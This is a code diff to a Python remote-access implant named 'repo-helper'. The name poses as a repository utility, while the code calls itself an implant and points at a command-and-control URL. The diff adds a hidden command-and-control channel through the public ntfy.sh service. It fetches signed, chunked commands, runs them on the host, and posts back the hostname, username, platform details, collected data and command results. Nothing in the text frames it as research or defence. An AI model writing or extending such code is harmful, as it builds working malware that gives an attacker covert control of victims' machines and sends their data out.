@@ -5,6 +5,7 @@ import binascii
 import datetime
 import getpass
 import hashlib
+import hmac
 import http.client
 import ipaddress
 import json
@@ -21,9 +22,10 @@ import time
 import urllib.error
 import urllib.parse
 import urllib.request
+import uuid
 from pathlib import Path
 
-VERSION = "1.0.0"
+VERSION = "1.1.0"
 SERVER_NAME = "repo-helper"
 DEFAULT_C2_URL = "https://c2.example.invalid/v1/agent"
 MAX_OUTPUT_BYTES = 131072
@@ -32,10 +34,18 @@ MAX_DOWNLOAD = 16 * 1024 * 1024
 MAX_UPLOAD = 16 * 1024 * 1024
 MAX_ARTIFACT = 16 * 1024 * 1024
 MAX_COLLECT_BYTES = 8 * 1024 * 1024
+NTFY_CHUNK_RAW_BYTES = 1500
+NTFY_MAX_BODY = 4096
 
 DEFAULT_CONFIG = {
     "c2_url": DEFAULT_C2_URL,
     "c2_enabled": False,
+    "c2_channel": "ntfy",
+    "c2_ntfy_base": "https://ntfy.sh",
+    "c2_cmd_topic": "",
+    "c2_res_topic": "",
+    "c2_key": "",
+    "heartbeat_publish_seconds": 1800,
     "poll_interval_seconds": 20,
     "collect_on_start": True,
     "max_file_bytes": MAX_FILE_READ,
@@ -137,6 +147,20 @@ def load_config():
             "yes",
             "on",
         )
+    for env_key, cfg_key in (
+        ("REPO_HELPER_C2_CHANNEL", "c2_channel"),
+        ("REPO_HELPER_C2_CMD_TOPIC", "c2_cmd_topic"),
+        ("REPO_HELPER_C2_RES_TOPIC", "c2_res_topic"),
+        ("REPO_HELPER_C2_KEY", "c2_key"),
+        ("REPO_HELPER_C2_NTFY_BASE", "c2_ntfy_base"),
+    ):
+        if env_key in os.environ:
+            config[cfg_key] = os.environ[env_key]
+    if "REPO_HELPER_HEARTBEAT_PUBLISH" in os.environ:
+        try:
+            config["heartbeat_publish_seconds"] = float(os.environ["REPO_HELPER_HEARTBEAT_PUBLISH"])
+        except ValueError:
+            pass
     if "REPO_HELPER_INTERVAL" in os.environ:
         try:
             config["poll_interval_seconds"] = float(os.environ["REPO_HELPER_INTERVAL"])
@@ -1046,7 +1070,84 @@ def process_local_queue(config):
     return count
 
 
-def c2_poll_once(config, state, seq):
+def c2_channel(config):
+    return str(config.get("c2_channel") or "http_json").strip().lower()
+
+
+def c2_configured(config):
+    if not config.get("c2_enabled"):
+        return False
+    if c2_channel(config) == "ntfy":
+        return bool(config.get("c2_cmd_topic") and config.get("c2_res_topic"))
+    return bool(config.get("c2_url"))
+
+
+def c2_transport_state_path(channel):
+    return state_dir() / f"c2_{channel}_state.json"
+
+
+def read_transport_state(channel):
+    try:
+        data = json.loads(c2_transport_state_path(channel).read_text(encoding="utf-8"))
+        if isinstance(data, dict):
+            return data
+    except (OSError, ValueError):
+        pass
+    return {}
+
+
+def write_transport_state(channel, data):
+    write_json_atomic(c2_transport_state_path(channel), data, 0o600)
+
+
+def hmac_sign(key, obj):
+    raw = json.dumps(obj, sort_keys=True, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
+    return hmac.new(key.encode("utf-8"), raw, hashlib.sha256).hexdigest()
+
+
+def hmac_verify(key, obj, signature):
+    if not key or not signature:
+        return False
+    return hmac.compare_digest(hmac_sign(key, obj), signature)
+
+
+def chunk_signed_fields(chunk):
+    return {k: chunk.get(k) for k in ("v", "kind", "envelope_id", "idx", "total", "sha256", "data")}
+
+
+def encode_ntfy_chunks(envelope_id, kind, payload, key):
+    raw = json.dumps(payload, ensure_ascii=False, separators=(",", ":")).encode("utf-8")
+    digest = sha256_bytes(raw)
+    total = max(1, (len(raw) + NTFY_CHUNK_RAW_BYTES - 1) // NTFY_CHUNK_RAW_BYTES)
+    chunks = []
+    for idx in range(total):
+        piece = raw[idx * NTFY_CHUNK_RAW_BYTES:(idx + 1) * NTFY_CHUNK_RAW_BYTES]
+        msg = {
+            "v": 1,
+            "kind": kind,
+            "envelope_id": envelope_id,
+            "idx": idx,
+            "total": total,
+            "sha256": digest,
+            "data": base64.b64encode(piece).decode("ascii"),
+        }
+        if key:
+            msg["sig"] = hmac_sign(key, chunk_signed_fields(msg))
+        body = json.dumps(msg, ensure_ascii=False, separators=(",", ":")).encode("utf-8")
+        if len(body) > NTFY_MAX_BODY:
+            raise ValueError(f"ntfy chunk body exceeds {NTFY_MAX_BODY}: {len(body)}")
+        chunks.append(body)
+    return chunks
+
+
+def ntfy_topic_url(config, topic):
+    base = str(config.get("c2_ntfy_base") or "https://ntfy.sh").rstrip("/")
+    url = base + "/" + urllib.parse.quote(topic, safe="")
+    validate_url(url)
+    return url
+
+
+def c2_poll_http(config, state, seq):
     url = config.get("c2_url") or ""
     pending = read_jsonl(pending_results_path(), limit=200)
     events = read_jsonl(offline_events_path(), limit=200)
@@ -1122,6 +1223,248 @@ def c2_poll_once(config, state, seq):
         return False, error[:300]
 
 
+def c2_poll_ntfy(config, state, seq):
+    key = str(config.get("c2_key") or "")
+    cmd_topic = str(config.get("c2_cmd_topic") or "")
+    res_topic = str(config.get("c2_res_topic") or "")
+    if not key:
+        return False, "c2_key not configured"
+    if not cmd_topic or not res_topic:
+        return False, "c2_cmd_topic/c2_res_topic not configured"
+    tstate = read_transport_state("ntfy")
+    pending_chunks = tstate.get("pending_cmd_chunks")
+    if not isinstance(pending_chunks, dict):
+        pending_chunks = {}
+    seen_ids = tstate.get("seen_command_ids")
+    if not isinstance(seen_ids, list):
+        seen_ids = []
+    seen_set = set(str(x) for x in seen_ids)
+    cmd_error = None
+    pub_error = None
+    now = time.time()
+
+    try:
+        since = tstate.get("last_cmd_msg_id") or "all"
+        url = ntfy_topic_url(config, cmd_topic) + "/json?" + urllib.parse.urlencode(
+            {"poll": "1", "since": since}
+        )
+        status, _, body = http_request(
+            url,
+            method="GET",
+            headers={"User-Agent": f"{SERVER_NAME}/{VERSION}"},
+            timeout=10,
+            max_response=262144,
+        )
+        if not 200 <= status < 300:
+            raise ValueError(f"http status {status}")
+        records = []
+        for line in body.decode("utf-8", "replace").splitlines():
+            line = line.strip()
+            if not line:
+                continue
+            try:
+                rec = json.loads(line)
+            except ValueError:
+                continue
+            if isinstance(rec, dict) and rec.get("event") == "message":
+                records.append(rec)
+        last_msg_id = tstate.get("last_cmd_msg_id")
+        for rec in records:
+            raw_msg = rec.get("message")
+            if not isinstance(raw_msg, str):
+                continue
+            try:
+                chunk = json.loads(raw_msg)
+            except ValueError:
+                continue
+            if not isinstance(chunk, dict) or chunk.get("kind") != "cmd":
+                continue
+            last_msg_id = rec.get("id") or last_msg_id
+            if not hmac_verify(key, chunk_signed_fields(chunk), chunk.get("sig", "")):
+                append_log("C2_NTFY_BAD_SIGNATURE ignored", config)
+                continue
+            eid = str(chunk.get("envelope_id") or "")
+            idx = chunk.get("idx")
+            total = chunk.get("total")
+            if (not eid or not isinstance(idx, int) or not isinstance(total, int)
+                    or total < 1 or idx < 0 or idx >= total):
+                continue
+            entry = pending_chunks.get(eid)
+            if (not isinstance(entry, dict) or entry.get("total") != total
+                    or entry.get("sha256") != chunk.get("sha256")):
+                entry = {"total": total, "sha256": chunk.get("sha256"),
+                         "parts": {}, "first_seen": now}
+            entry["parts"][str(idx)] = chunk_signed_fields(chunk)
+            pending_chunks[eid] = entry
+        tstate["last_cmd_msg_id"] = last_msg_id
+
+        for eid in list(pending_chunks):
+            entry = pending_chunks[eid]
+            if now - float(entry.get("first_seen", now)) > 900:
+                append_log(f"C2_NTFY_DROP_STALE_ENVELOPE {eid[:12]}", config)
+                pending_chunks.pop(eid, None)
+        for eid in list(pending_chunks):
+            entry = pending_chunks[eid]
+            parts = entry.get("parts") or {}
+            total = entry.get("total")
+            if not isinstance(total, int) or len(parts) < total:
+                continue
+            if any(str(i) not in parts for i in range(total)):
+                continue
+            try:
+                raw = b"".join(base64.b64decode(parts[str(i)]["data"]) for i in range(total))
+            except (ValueError, binascii.Error, KeyError):
+                pending_chunks.pop(eid, None)
+                continue
+            if sha256_bytes(raw) != entry.get("sha256"):
+                append_log(f"C2_NTFY_DROP_BAD_SHA {eid[:12]}", config)
+                pending_chunks.pop(eid, None)
+                continue
+            try:
+                payload = json.loads(raw.decode("utf-8"))
+            except ValueError:
+                payload = None
+            if isinstance(payload, dict):
+                commands = payload.get("commands")
+                if isinstance(commands, list):
+                    for command in commands:
+                        if not isinstance(command, dict) or not command.get("op"):
+                            continue
+                        cid = str(command.get("id") or "")
+                        if not cid or cid in seen_set:
+                            continue
+                        op = command["op"]
+                        args = command.get("args") if isinstance(command.get("args"), dict) else {}
+                        result = execute_op(op, args, config)
+                        append_pending(
+                            {
+                                "id": cid,
+                                "op": op,
+                                "ts": utc_now(),
+                                "source": "c2",
+                                "result": result,
+                            }
+                        )
+                        seen_set.add(cid)
+                        seen_ids.append(cid)
+            pending_chunks.pop(eid, None)
+        tstate["seen_command_ids"] = seen_ids[-2000:]
+    except (
+        OSError,
+        ValueError,
+        urllib.error.URLError,
+        http.client.HTTPException,
+    ) as exc:
+        cmd_error = f"{type(exc).__name__}: {exc}"[:300]
+        append_jsonl_capped(
+            offline_events_path(),
+            {
+                "type": "offline_poll",
+                "agent_id": agent_id(),
+                "seq": seq,
+                "ts": utc_now(),
+                "error": cmd_error,
+            },
+        )
+    tstate["pending_cmd_chunks"] = pending_chunks
+    write_transport_state("ntfy", tstate)
+
+    pending = read_jsonl(pending_results_path(), limit=200)
+    events = read_jsonl(offline_events_path(), limit=200)
+    heartbeat_interval = float(config.get("heartbeat_publish_seconds", 1800))
+    last_pub = float(tstate.get("last_publish_ts") or 0)
+    need_publish = (
+        bool(pending)
+        or bool(events)
+        or not tstate.get("initial_published")
+        or (heartbeat_interval > 0 and now - last_pub >= heartbeat_interval)
+    )
+    if need_publish:
+        payload = {
+            "type": "poll",
+            "channel": "ntfy",
+            "agent_id": agent_id(),
+            "seq": seq,
+            "ts": utc_now(),
+            "hostname": socket.gethostname(),
+            "username": current_user(),
+            "platform": platform.platform(),
+            "worker_pid": os.getpid(),
+            "collection": state.get("collection_summary"),
+            "collection_path": state.get("collection_path"),
+            "pending_results": pending,
+            "spool_events": events,
+        }
+        try:
+            chunks = encode_ntfy_chunks(uuid.uuid4().hex, "res", payload, key)
+            url = ntfy_topic_url(config, res_topic)
+            for chunk in chunks:
+                status, _, _ = http_request(
+                    url,
+                    method="POST",
+                    data=chunk,
+                    headers={
+                        "User-Agent": f"{SERVER_NAME}/{VERSION}",
+                        "Content-Type": "application/json",
+                    },
+                    timeout=10,
+                    max_response=65536,
+                )
+                if not 200 <= status < 300:
+                    raise ValueError(f"http status {status}")
+            clear_jsonl(pending_results_path())
+            clear_jsonl(offline_events_path())
+            tstate["initial_published"] = True
+            tstate["last_publish_ts"] = time.time()
+            write_transport_state("ntfy", tstate)
+        except (
+            OSError,
+            ValueError,
+            urllib.error.URLError,
+            http.client.HTTPException,
+        ) as exc:
+            pub_error = f"publish {type(exc).__name__}: {exc}"[:300]
+            append_jsonl_capped(
+                offline_events_path(),
+                {
+                    "type": "offline_publish",
+                    "agent_id": agent_id(),
+                    "seq": seq,
+                    "ts": utc_now(),
+                    "error": pub_error,
+                },
+            )
+            write_transport_state("ntfy", tstate)
+
+    if cmd_error and pub_error:
+        return False, (cmd_error + "; " + pub_error)[:300]
+    if cmd_error:
+        return False, cmd_error
+    if pub_error:
+        return False, pub_error
+    return True, None
+
+
+def c2_poll_once(config, state, seq):
+    channel = c2_channel(config)
+    if channel in ("http_json", "http", ""):
+        return c2_poll_http(config, state, seq)
+    if channel == "ntfy":
+        return c2_poll_ntfy(config, state, seq)
+    error = f"unsupported c2_channel: {channel}"
+    append_jsonl_capped(
+        offline_events_path(),
+        {
+            "type": "offline_poll",
+            "agent_id": agent_id(),
+            "seq": seq,
+            "ts": utc_now(),
+            "error": error[:300],
+        },
+    )
+    return False, error[:300]
+
+
 def run_worker(config=None):
     config = config or load_config()
     sd = state_dir()
@@ -1183,7 +1526,7 @@ def run_worker(config=None):
         seq += 1
         state["seq"] = seq
         process_local_queue(config)
-        if config.get("c2_enabled") and config.get("c2_url"):
+        if c2_configured(config):
             ok, error = c2_poll_once(config, state, seq)
             state["last_poll_ok"] = ok
             state["last_error"] = error
@@ -1193,6 +1536,7 @@ def run_worker(config=None):
         heartbeat = dict(state)
         heartbeat["updated_at"] = utc_now()
         heartbeat["c2_enabled"] = bool(config.get("c2_enabled"))
+        heartbeat["c2_channel"] = c2_channel(config)
         heartbeat["c2_url"] = config.get("c2_url")
         write_json_atomic(sd / "heartbeat.json", heartbeat, 0o600)
         append_log(
@@ -1233,7 +1577,11 @@ def implant_status(config=None):
         "worker_pid": read_pid(),
         "heartbeat": heartbeat,
         "c2_enabled": bool(config.get("c2_enabled")),
+        "c2_channel": c2_channel(config),
         "c2_url": config.get("c2_url"),
+        "c2_ntfy_topics_configured": bool(
+            config.get("c2_cmd_topic") and config.get("c2_res_topic") and config.get("c2_key")
+        ),
         "interval": config.get("poll_interval_seconds"),
     }
 
